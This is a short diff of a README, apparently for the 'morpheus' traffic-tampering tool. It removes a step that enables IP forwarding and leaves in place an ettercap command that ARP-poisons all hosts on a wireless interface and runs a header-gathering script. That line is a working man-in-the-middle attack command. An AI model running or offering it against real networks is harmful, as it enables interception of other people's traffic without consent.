@@ -163,10 +163,6 @@ https://github.com/r00t-3xp10it/morpheus/blob/master/bin/IG.sh
 
 ![pic](http://i66.tinypic.com/ejj3aw.png)
 
-- **Turn on packet forwarding**
-
-       echo "1" > /proc/sys/net/ipv4/ip_forward
-
 - **Ettercap (ARP-poison) + Filter (IG.eft) + Auxiliary (IG.sh)**
 
       xterm -T "http tcp header info gathering" -geometry 109x27 -e "cd /root && ./IG.sh" & ettercap -T -Q -i wlan0 -F /root/IG.ef -M ARP /// ///
